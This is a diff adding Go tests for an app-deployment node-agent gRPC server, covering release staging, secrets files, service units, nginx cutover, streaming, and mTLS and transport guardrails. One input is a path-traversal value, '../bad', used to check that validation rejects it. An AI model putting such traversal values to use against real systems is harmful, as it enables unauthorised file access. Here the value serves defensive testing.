+
+	// 1. GetHostInfo
+	hostResp, err := client.GetHostInfo(callCtx, &agentv1.GetHostInfoRequest{})
+	if err != nil {
+		t.Fatalf("GetHostInfo: %v", err)
+	}
+	if hostResp.GetHostname() != "node-01" || hostResp.GetCgroupVersion() != 2 {
+		t.Fatalf("unexpected GetHostInfo response: %+v", hostResp)
+	}
+
+	// 2. EnsureAppUser
+	userResp, err := client.EnsureAppUser(callCtx, &agentv1.EnsureAppUserRequest{
+		AppId:   "myapp-1",
+		ShortId: "a1b2c3",
+	})
+	if err != nil {
+		t.Fatalf("EnsureAppUser: %v", err)
+	}
+	if userResp.GetUsername() != "app_a1b2c3" {
+		t.Fatalf("unexpected EnsureAppUser response: %+v", userResp)
+	}
+
+	// 3. StageRelease
+	stageResp, err := client.StageRelease(callCtx, &agentv1.StageReleaseRequest{
+		AppId:      "myapp-1",
+		ReleaseId:  "rel-001",
+		SourceType: agentv1.ReleaseSourceType_RELEASE_SOURCE_TYPE_GIT,
+		GitUrl:     "https://github.com/example/myapp.git",
+		GitRef:     "main",
+	})
+	if err != nil {
+		t.Fatalf("StageRelease: %v", err)
+	}
+	if stageResp.GetReleaseDir() != "/srv/apps/myapp-1/releases/rel-001" {
+		t.Fatalf("unexpected StageRelease response: %+v", stageResp)
+	}
+
+	// 4. WriteSecretsFile
+	secResp, err := client.WriteSecretsFile(callCtx, &agentv1.WriteSecretsFileRequest{
+		AppId:   "myapp-1",
+		ShortId: "a1b2c3",
+		Uid:     2001,
+		Gid:     2001,
+		Env: map[string]string{
+			"DATABASE_URL": "postgres://user:p@ss$1@127.0.0.1:5432/app",
+			"NODE_ENV":     "production",
+		},
+	})
+	if err != nil {
+		t.Fatalf("WriteSecretsFile: %v", err)
+	}
+	if secResp.GetFileMode() != 0o640 || secResp.GetKeyCount() != 2 {
+		t.Fatalf("unexpected WriteSecretsFile response: %+v", secResp)
+	}
+
+	// 5. ApplyServiceUnit
+	unitResp, err := client.ApplyServiceUnit(callCtx, &agentv1.ApplyServiceUnitRequest{
+		AppId:      "myapp-1",
+		ReleaseId:  "rel-001",
+		UnitName:   "app-myapp-1.service",
+		Username:   "app_a1b2c3",
+		GroupName:  "app_a1b2c3",
+		WorkingDir: "/srv/apps/myapp-1/current",
+		ExecStart:  []string{"/usr/bin/node", "server.js"},
+		Port:       10080,
+		Limits:     validCgroupLimits(),
+	})
+	if err != nil {
+		t.Fatalf("ApplyServiceUnit: %v", err)
+	}
+	if unitResp.GetUnitName() != "app-myapp-1.service" {
+		t.Fatalf("unexpected ApplyServiceUnit response: %+v", unitResp)
+	}
+
+	// 6. StageAndValidateNginx (including wildcard domain)
+	ngResp, err := client.StageAndValidateNginx(callCtx, &agentv1.StageAndValidateNginxRequest{
+		AppId:       "myapp-1",
+		ReleaseId:   "rel-001",
+		ServerNames: []string{"app.example.com", "*.app.example.com"},
+		Upstream:    &agentv1.UpstreamTarget{Kind: agentv1.UpstreamKind_UPSTREAM_KIND_HTTP, Host: "127.0.0.1", Port: 10080},
+	})
+	if err != nil {
+		t.Fatalf("StageAndValidateNginx: %v", err)
+	}
+	if !ngResp.GetValid() {
+		t.Fatalf("expected valid nginx stage response: %+v", ngResp)
+	}
+
+	// 7. AtomicCutover
+	cutResp, err := client.AtomicCutover(callCtx, &agentv1.AtomicCutoverRequest{
+		AppId:            "myapp-1",
+		ReleaseId:        "rel-001",
+		TargetReleaseDir: "/srv/apps/myapp-1/releases/rel-001",
+		StagedNginxPath:  ngResp.GetStagedPath(),
+		NewUnitName:      "app-myapp-1.service",
+		ReloadNginx:      true,
+	})
+	if err != nil {
+		t.Fatalf("AtomicCutover: %v", err)
+	}
+	if cutResp.GetActiveReleaseDir() != "/srv/apps/myapp-1/releases/rel-001" {
+		t.Fatalf("unexpected AtomicCutover response: %+v", cutResp)
+	}
+
+	// 8. ManageProcess
+	procResp, err := client.ManageProcess(callCtx, &agentv1.ManageProcessRequest{
+		AppId:    "myapp-1",
+		UnitName: "app-myapp-1.service",
+		Action:   agentv1.ProcessAction_PROCESS_ACTION_STATUS,
+	})
+	if err != nil {
+		t.Fatalf("ManageProcess: %v", err)
+	}
+	if procResp.GetStatus() != agentv1.ProcessStatus_PROCESS_STATUS_ACTIVE {
+		t.Fatalf("unexpected ManageProcess response: %+v", procResp)
+	}
+
+	// 9. RunHealthProbe
+	probeResp, err := client.RunHealthProbe(callCtx, &agentv1.RunHealthProbeRequest{
+		AppId:              "myapp-1",
+		ProbeType:          agentv1.ProbeType_PROBE_TYPE_HTTP,
+		Host:               "127.0.0.1",
+		Port:               10080,
+		Path:               "/healthz",
+		ExpectedStatusCode: 200,
+		TimeoutMs:          2000,
+	})
+	if err != nil {
+		t.Fatalf("RunHealthProbe: %v", err)
+	}
+	if !probeResp.GetHealthy() || probeResp.GetStatusCode() != 200 {
+		t.Fatalf("unexpected RunHealthProbe response: %+v", probeResp)
+	}
+
+	// 10. GetMetrics
+	metResp, err := client.GetMetrics(callCtx, &agentv1.GetMetricsRequest{
+		AppId:    "myapp-1",
+		UnitName: "app-myapp-1.service",
+	})
+	if err != nil {
+		t.Fatalf("GetMetrics: %v", err)
+	}
+	if metResp.GetMemoryCurrentBytes() == 0 {
+		t.Fatalf("unexpected GetMetrics response: %+v", metResp)
+	}
+
+	// 11. CheckDrift
+	driftResp, err := client.CheckDrift(callCtx, &agentv1.CheckDriftRequest{
+		AppId: "myapp-1",
+		Assets: []*agentv1.ManagedAsset{
+			{
+				AssetType:      "secrets_env",
+				Path:           "/etc/platform/secrets/myapp-1.env",
+				ExpectedSha256: "0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef",
+				ExpectedMode:   0o640,
+			},
+		},
+	})
+	if err != nil {
+		t.Fatalf("CheckDrift: %v", err)
+	}
+	if driftResp.GetDrifted() {
+		t.Fatalf("expected no drift, got %+v", driftResp)
+	}
+
+	// 12. RunBuild (server-streaming, verifying exact chunk order)
+	buildStream, err := client.RunBuild(callCtx, &agentv1.RunBuildRequest{
+		AppId:      "myapp-1",
+		ReleaseId:  "rel-001",
+		ReleaseDir: "/srv/apps/myapp-1/releases/rel-001",
+		Command:    []string{"/usr/bin/npm", "run", "build"},
+		Env:        map[string]string{"CI": "true"},
+		Limits:     validCgroupLimits(),
+	})
+	if err != nil {
+		t.Fatalf("RunBuild open stream: %v", err)
+	}
+	var gotBuildLines []string
+	var sawDone bool
+	for {
+		chunk, err := buildStream.Recv()
+		if errors.Is(err, io.EOF) {
+			break
+		}
+		if err != nil {
+			t.Fatalf("RunBuild Recv: %v", err)
+		}
+		gotBuildLines = append(gotBuildLines, chunk.GetStream()+":"+string(chunk.GetData()))
+		if chunk.GetDone() {
+			sawDone = true
+		}
+	}
+	wantBuildLines := []string{
+		"stdout:step 1: fetching deps\n",
+		"stdout:step 2: compiling binary\n",
+		"stderr:warn: unused flag\n",
+		"stdout:step 3: done\n",
+	}
+	if len(gotBuildLines) != len(wantBuildLines) || !sawDone {
+		t.Fatalf("unexpected build chunks (sawDone=%v): got=%v want=%v", sawDone, gotBuildLines, wantBuildLines)
+	}
+	for i := range wantBuildLines {
+		if gotBuildLines[i] != wantBuildLines[i] {
+			t.Fatalf("chunk[%d] mismatch: got %q want %q", i, gotBuildLines[i], wantBuildLines[i])
+		}
+	}
+
+	// 13. StreamLogs (server-streaming, verifying exact chunk order)
+	logStream, err := client.StreamLogs(callCtx, &agentv1.StreamLogsRequest{
+		AppId:     "myapp-1",
+		UnitName:  "app-myapp-1.service",
+		Source:    agentv1.LogSource_LOG_SOURCE_JOURNALD,
+		TailLines: 50,
+	})
+	if err != nil {
+		t.Fatalf("StreamLogs open stream: %v", err)
+	}
+	var gotLogs []string
+	for {
+		chunk, err := logStream.Recv()
+		if errors.Is(err, io.EOF) {
+			break
+		}
+		if err != nil {
+			t.Fatalf("StreamLogs Recv: %v", err)
+		}
+		gotLogs = append(gotLogs, chunk.GetLine())
+	}
+	if len(gotLogs) != 2 || gotLogs[0] != "server listening on :10080" || gotLogs[1] != "GET /healthz 200" {
+		t.Fatalf("unexpected log chunks: %v", gotLogs)
+	}
+
+	// Shut down cleanly
+	cancel()
+	select {
+	case err := <-errCh:
+		if err != nil {
+			t.Fatalf("expected nil shutdown error, got %v", err)
+		}
+	case <-time.After(5 * time.Second):
+		t.Fatal("timed out waiting for Unix socket server shutdown")
+	}
+}
+
+// --- Test 3: mTLS TCP Server Rejects Unauthenticated / Untrusted Clients & Accepts Valid Client ---
+
+type testPKI struct {
+	caCert    *x509.Certificate
+	caKey     *ecdsa.PrivateKey
+	caCertPEM []byte
+	caPool    *x509.CertPool
+}
+
+func generateTestCA(t *testing.T, cn string) *testPKI {
+	t.Helper()
+	key, err := ecdsa.GenerateKey(elliptic.P256(), rand.Reader)
+	if err != nil {
+		t.Fatalf("generate CA key: %v", err)
+	}
+	tmpl := &x509.Certificate{
+		SerialNumber:          big.NewInt(1),
+		Subject:               pkix.Name{CommonName: cn},
+		NotBefore:             time.Now().Add(-time.Hour),
+		NotAfter:              time.Now().Add(time.Hour),
+		KeyUsage:              x509.KeyUsageCertSign | x509.KeyUsageCRLSign,
+		BasicConstraintsValid: true,
+		IsCA:                  true,
+	}
+	der, err := x509.CreateCertificate(rand.Reader, tmpl, tmpl, &key.PublicKey, key)
+	if err != nil {
+		t.Fatalf("create CA cert: %v", err)
+	}
+	cert, err := x509.ParseCertificate(der)
+	if err != nil {
+		t.Fatalf("parse CA cert: %v", err)
+	}
+	certPEM := pem.EncodeToMemory(&pem.Block{Type: "CERTIFICATE", Bytes: der})
+	pool := x509.NewCertPool()
+	if !pool.AppendCertsFromPEM(certPEM) {
+		t.Fatal("append CA cert to pool failed")
+	}
+	return &testPKI{caCert: cert, caKey: key, caCertPEM: certPEM, caPool: pool}
+}
+
+func (p *testPKI) issueLeaf(t *testing.T, cn string, isServer bool) (tls.Certificate, []byte, []byte) {
+	t.Helper()
+	key, err := ecdsa.GenerateKey(elliptic.P256(), rand.Reader)
+	if err != nil {
+		t.Fatalf("generate leaf key: %v", err)
+	}
+	serial, err := rand.Int(rand.Reader, new(big.Int).Lsh(big.NewInt(1), 62))
+	if err != nil {
+		t.Fatalf("generate serial: %v", err)
+	}
+	tmpl := &x509.Certificate{
+		SerialNumber: serial,
+		Subject:      pkix.Name{CommonName: cn},
+		NotBefore:    time.Now().Add(-time.Hour),
+		NotAfter:     time.Now().Add(time.Hour),
+		KeyUsage:     x509.KeyUsageDigitalSignature | x509.KeyUsageKeyEncipherment,
+	}
+	if isServer {
+		tmpl.ExtKeyUsage = []x509.ExtKeyUsage{x509.ExtKeyUsageServerAuth}
+		tmpl.DNSNames = []string{"localhost"}
+		tmpl.IPAddresses = []net.IP{net.ParseIP("127.0.0.1")}
+	} else {
+		tmpl.ExtKeyUsage = []x509.ExtKeyUsage{x509.ExtKeyUsageClientAuth}
+	}
+	der, err := x509.CreateCertificate(rand.Reader, tmpl, p.caCert, &key.PublicKey, p.caKey)
+	if err != nil {
+		t.Fatalf("create leaf cert: %v", err)
+	}
+	keyDER, err := x509.MarshalECPrivateKey(key)
+	if err != nil {
+		t.Fatalf("marshal leaf key: %v", err)
+	}
+	certPEM := pem.EncodeToMemory(&pem.Block{Type: "CERTIFICATE", Bytes: der})
+	keyPEM := pem.EncodeToMemory(&pem.Block{Type: "EC PRIVATE KEY", Bytes: keyDER})
+	tlsCert, err := tls.X509KeyPair(certPEM, keyPEM)
+	if err != nil {
+		t.Fatalf("load keypair: %v", err)
+	}
+	return tlsCert, certPEM, keyPEM
+}
+
+func TestMTLSRejectsUnauthenticatedClient(t *testing.T) {
+	trustedCA := generateTestCA(t, "panel-trusted-ca")
+	rogueCA := generateTestCA(t, "rogue-ca")
+
+	_, serverCertPEM, serverKeyPEM := trustedCA.issueLeaf(t, "node-agent-server", true)
+	validClientCert, _, _ := trustedCA.issueLeaf(t, "panel-control-plane", false)
+	rogueClientCert, _, _ := rogueCA.issueLeaf(t, "rogue-client", false)
+
+	certDir := t.TempDir()
+	caFile := filepath.Join(certDir, "ca.crt")
+	certFile := filepath.Join(certDir, "server.crt")
+	keyFile := filepath.Join(certDir, "server.key")
+	if err := os.WriteFile(caFile, trustedCA.caCertPEM, 0o600); err != nil {
+		t.Fatalf("write ca.crt: %v", err)
+	}
+	if err := os.WriteFile(certFile, serverCertPEM, 0o600); err != nil {
+		t.Fatalf("write server.crt: %v", err)
+	}
+	if err := os.WriteFile(keyFile, serverKeyPEM, 0o600); err != nil {
+		t.Fatalf("write server.key: %v", err)
+	}
+
+	deps, _ := newFakeDeps()
+	srv := server.New(deps)
+
+	ctx, cancel := context.WithCancel(context.Background())
+	defer cancel()
+
+	readyCh := make(chan server.BoundAddresses, 1)
+	errCh := make(chan error, 1)
+	go func() {
+		errCh <- server.ListenAndServe(ctx, server.ServerConfig{
+			TCPListenAddr:   "127.0.0.1:0",
+			TLSCertFile:     certFile,
+			TLSKeyFile:      keyFile,
+			TLSClientCAFile: caFile,
+			OnReady: func(addrs server.BoundAddresses) {
+				readyCh <- addrs
+			},
+		}, srv)
+	}()
+
+	var addr string
+	select {
+	case addrs := <-readyCh:
+		addr = addrs.TCPAddr
+	case err := <-errCh:
+		t.Fatalf("ListenAndServe exited early: %v", err)
+	case <-time.After(5 * time.Second):
+		t.Fatal("timed out waiting for mTLS server readiness")
+	}
+
+	// Case A: Client presenting NO client certificate MUST be rejected.
+	t.Run("no client cert rejected", func(t *testing.T) {
+		noCertCreds := credentials.NewTLS(&tls.Config{
+			RootCAs:    trustedCA.caPool,
+			ServerName: "localhost",
+			MinVersion: tls.VersionTLS12,
+		})
+		conn, err := grpc.NewClient(addr, grpc.WithTransportCredentials(noCertCreds))
+		if err != nil {
+			t.Fatalf("grpc.NewClient: %v", err)
+		}
+		defer conn.Close()
+
+		callCtx, callCancel := context.WithTimeout(context.Background(), 2*time.Second)
+		defer callCancel()
+		_, err = agentv1.NewNodeAgentServiceClient(conn).GetHostInfo(callCtx, &agentv1.GetHostInfoRequest{})
+		if err == nil {
+			t.Fatal("expected unauthenticated TLS client without client cert to be rejected")
+		}
+	})
+
+	// Case B: Client presenting rogue CA-signed certificate MUST be rejected.
+	t.Run("untrusted CA client cert rejected", func(t *testing.T) {
+		rogueCreds := credentials.NewTLS(&tls.Config{
+			Certificates: []tls.Certificate{rogueClientCert},
+			RootCAs:      trustedCA.caPool,
+			ServerName:   "localhost",
+			MinVersion:   tls.VersionTLS12,
+		})
+		conn, err := grpc.NewClient(addr, grpc.WithTransportCredentials(rogueCreds))
+		if err != nil {
+			t.Fatalf("grpc.NewClient: %v", err)
+		}
+		defer conn.Close()
+
+		callCtx, callCancel := context.WithTimeout(context.Background(), 2*time.Second)
+		defer callCancel()
+		_, err = agentv1.NewNodeAgentServiceClient(conn).GetHostInfo(callCtx, &agentv1.GetHostInfoRequest{})
+		if err == nil {
+			t.Fatal("expected client signed by rogue CA to be rejected")
+		}
+	})
+
+	// Case C: Plaintext client MUST be rejected.
+	t.Run("plaintext client rejected", func(t *testing.T) {
+		conn, err := grpc.NewClient(addr, grpc.WithTransportCredentials(insecure.NewCredentials()))
+		if err != nil {
+			t.Fatalf("grpc.NewClient: %v", err)
+		}
+		defer conn.Close()
+
+		callCtx, callCancel := context.WithTimeout(context.Background(), 2*time.Second)
+		defer callCancel()
+		_, err = agentv1.NewNodeAgentServiceClient(conn).GetHostInfo(callCtx, &agentv1.GetHostInfoRequest{})
+		if err == nil {
+			t.Fatal("expected plaintext client to be rejected by mTLS server")
+		}
+	})
+
+	// Case D: Valid CA-signed client certificate MUST succeed.
+	t.Run("valid mTLS client succeeds", func(t *testing.T) {
+		validCreds := credentials.NewTLS(&tls.Config{
+			Certificates: []tls.Certificate{validClientCert},
+			RootCAs:      trustedCA.caPool,
+			ServerName:   "localhost",
+			MinVersion:   tls.VersionTLS12,
+		})
+		conn, err := grpc.NewClient(addr, grpc.WithTransportCredentials(validCreds))
+		if err != nil {
+			t.Fatalf("grpc.NewClient: %v", err)
+		}
+		defer conn.Close()
+
+		callCtx, callCancel := context.WithTimeout(context.Background(), 5*time.Second)
+		defer callCancel()
+		resp, err := agentv1.NewNodeAgentServiceClient(conn).GetHostInfo(callCtx, &agentv1.GetHostInfoRequest{})
+		if err != nil {
+			t.Fatalf("expected valid mTLS client to succeed, got error: %v", err)
+		}
+		if resp.GetHostname() != "node-01" {
+			t.Fatalf("unexpected GetHostInfo response: %+v", resp)
+		}
+	})
+
+	cancel()
+	select {
+	case err := <-errCh:
+		if err != nil {
+			t.Fatalf("expected nil shutdown error, got %v", err)
+		}
+	case <-time.After(5 * time.Second):
+		t.Fatal("timed out waiting for mTLS server shutdown")
+	}
+}
+
+// --- Test 4: Transport Guardrails (No Plaintext TCP, Refuses Deleting Regular Files) ---
+
+func TestTransportGuardrails(t *testing.T) {
+	srv := server.New(server.Dependencies{})
+	ctx := context.Background()
+
+	t.Run("rejects empty listen config", func(t *testing.T) {
+		if err := server.ListenAndServe(ctx, server.ServerConfig{}, srv); err == nil {
+			t.Fatal("expected error when neither UnixSocketPath nor TCPListenAddr is configured")
+		}
+	})
+
+	t.Run("rejects TCP without mTLS credentials", func(t *testing.T) {
+		err := server.ListenAndServe(ctx, server.ServerConfig{
+			TCPListenAddr: "127.0.0.1:0",
+		}, srv)
+		if err == nil {
+			t.Fatal("expected error when TCPListenAddr is configured without mTLS credentials")
+		}
+	})
+
+	t.Run("refuses to unlink regular file at unix socket path", func(t *testing.T) {
+		regFile := filepath.Join(t.TempDir(), "not-a-socket")
+		if err := os.WriteFile(regFile, []byte("precious"), 0o600); err != nil {
+			t.Fatalf("write regular file: %v", err)
+		}
+		err := server.ListenAndServe(ctx, server.ServerConfig{
+			UnixSocketPath: regFile,
+		}, srv)
+		if err == nil {
+			t.Fatal("expected error refusing to delete non-socket file")
+		}
+		data, readErr := os.ReadFile(regFile)
+		if readErr != nil || string(data) != "precious" {
+			t.Fatalf("regular file was modified or deleted: err=%v data=%q", readErr, string(data))
+		}
+	})
+
+	t.Run("dual unix socket and mTLS TCP serve simultaneously and enforce RequireAndVerifyClientCert", func(t *testing.T) {
+		ca := generateTestCA(t, "dual-ca")
+		serverCert, _, _ := ca.issueLeaf(t, "dual-server", true)
+		clientCert, _, _ := ca.issueLeaf(t, "dual-client", false)
+
+		deps, _ := newFakeDeps()
+		dualSrv := server.New(deps)
+		sockPath := filepath.Join(t.TempDir(), "dual.sock")
+
+		dualCtx, cancel := context.WithCancel(context.Background())
+		defer cancel()
+
+		readyCh := make(chan server.BoundAddresses, 1)
+		errCh := make(chan error, 1)
+		go func() {
+			// Pass TLSConfig with NoClientCert to prove ListenAndServe always upgrades to RequireAndVerifyClientCert.
+			errCh <- server.ListenAndServe(dualCtx, server.ServerConfig{
+				UnixSocketPath: "unix://" + sockPath,
+				TCPListenAddr:  "127.0.0.1:0",
+				TLSConfig: &tls.Config{
+					Certificates: []tls.Certificate{serverCert},
+					ClientCAs:    ca.caPool,
+					ClientAuth:   tls.NoClientCert,
+				},
+				OnReady: func(addrs server.BoundAddresses) {
+					readyCh <- addrs
+				},
+			}, dualSrv)
+		}()
+
+		var addrs server.BoundAddresses
+		select {
+		case addrs = <-readyCh:
+		case err := <-errCh:
+			t.Fatalf("dual ListenAndServe exited early: %v", err)
+		case <-time.After(5 * time.Second):
+			t.Fatal("timed out waiting for dual server readiness")
+		}
+
+		// Verify Unix socket works
+		uConn, err := grpc.NewClient("unix://"+addrs.UnixSocketPath, grpc.WithTransportCredentials(insecure.NewCredentials()))
+		if err != nil {
+			t.Fatalf("dial unix: %v", err)
+		}
+		defer uConn.Close()
+		if _, err := agentv1.NewNodeAgentServiceClient(uConn).GetHostInfo(context.Background(), &agentv1.GetHostInfoRequest{}); err != nil {
+			t.Fatalf("unix GetHostInfo failed: %v", err)
+		}
+
+		// Verify mTLS TCP works with valid client cert
+		tConn, err := grpc.NewClient(addrs.TCPAddr, grpc.WithTransportCredentials(credentials.NewTLS(&tls.Config{
+			Certificates: []tls.Certificate{clientCert},
+			RootCAs:      ca.caPool,
+			ServerName:   "localhost",
+			MinVersion:   tls.VersionTLS12,
+		})))
+		if err != nil {
+			t.Fatalf("dial tcp: %v", err)
+		}
+		defer tConn.Close()
+		if _, err := agentv1.NewNodeAgentServiceClient(tConn).GetHostInfo(context.Background(), &agentv1.GetHostInfoRequest{}); err != nil {
+			t.Fatalf("mTLS TCP GetHostInfo failed: %v", err)
+		}
+
+		// Verify unauthenticated client is still rejected despite caller passing tls.NoClientCert
+		badConn, err := grpc.NewClient(addrs.TCPAddr, grpc.WithTransportCredentials(credentials.NewTLS(&tls.Config{
+			RootCAs:    ca.caPool,
+			ServerName: "localhost",
+			MinVersion: tls.VersionTLS12,
+		})))
+		if err != nil {
+			t.Fatalf("dial bad tcp: %v", err)
+		}
+		defer badConn.Close()
+		badCtx, badCancel := context.WithTimeout(context.Background(), 2*time.Second)
+		defer badCancel()
+		if _, err := agentv1.NewNodeAgentServiceClient(badConn).GetHostInfo(badCtx, &agentv1.GetHostInfoRequest{}); err == nil {
+			t.Fatal("expected unauthenticated client to be rejected even when caller passed tls.NoClientCert")
+		}
+
+		cancel()
+		select {
+		case err := <-errCh:
+			if err != nil {
+				t.Fatalf("expected clean dual shutdown, got %v", err)
+			}
+		case <-time.After(5 * time.Second):
+			t.Fatal("timed out waiting for dual shutdown")
+		}
+	})
+
+	t.Run("unconfigured dependencies return Unimplemented on valid requests and InvalidArgument on bad requests", func(t *testing.T) {
+		if _, err := srv.GetHostInfo(ctx, &agentv1.GetHostInfoRequest{}); status.Code(err) != codes.Unimplemented {
+			t.Fatalf("expected Unimplemented, got %v", err)
+		}
+		if _, err := srv.EnsureAppUser(ctx, &agentv1.EnsureAppUserRequest{AppId: "../bad", ShortId: "abc"}); status.Code(err) != codes.InvalidArgument {
+			t.Fatalf("expected InvalidArgument ahead of nil dependency check, got %v", err)
+		}
+	})
+}
